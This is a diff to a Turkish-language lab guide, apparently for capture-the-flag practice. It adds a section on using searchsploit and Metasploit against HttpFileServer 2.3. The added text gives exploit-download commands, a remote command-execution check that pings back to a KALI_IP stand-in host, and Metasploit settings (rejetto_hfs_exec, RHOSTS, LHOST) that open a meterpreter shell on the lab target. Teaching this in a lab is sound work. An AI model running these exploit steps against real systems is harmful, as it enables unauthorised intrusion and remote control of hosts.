@@ -122,6 +122,45 @@ run
 
 Doğrudan `nt authority\system` olduysan 5. bölüme gerek yok, flag'i oku.
 
+### 3.1. searchsploit örneği
+
+Ayrıntılı anlatım: [LinuxVM, searchsploit](LinuxVM.md#51-searchsploit-hazır-exploit-bul-ve-kullan). Windows'ta en bilinen örneklerden biri:
+
+**nmap çıktısı:** `80/tcp open http HttpFileServer httpd 2.3`
+
+```bash
+searchsploit HttpFileServer 2.3
+searchsploit -m 49125
+grep -i usage 49125.py
+```
+
+Dosyanın içinde kullanımı yazar: hedef adres, kapı ve çalıştırılacak komut. Bu exploit komutun sonucunu ekranda **göstermez**. Çalışıp çalışmadığını ping ile anla.
+
+Kali'de birinci terminal:
+
+```bash
+sudo tcpdump -ni any icmp
+```
+
+Kali'de ikinci terminal (`KALI_IP` yerine kendi adresin):
+
+```bash
+python3 49125.py $IP 80 "cmd.exe /c ping KALI_IP"
+```
+
+Birinci terminalde hedefin adresinden `echo request` satırları geliyorsa exploit çalışıyor. İçeri girmek için Metasploit daha kolaydır:
+
+```text
+msfconsole
+search rejetto_hfs_exec
+use 0
+set RHOSTS 192.168.56.110
+set LHOST KALI_IP
+run
+```
+
+`meterpreter >` yazısı gelince `shell` yaz; Windows komut satırına geçersin.
+
 ## 4. Flag'i ara
 
 Buradan sonraki komutlar **hedef Windows'ta** yazılır. PowerShell açık değilse `powershell` yaz.
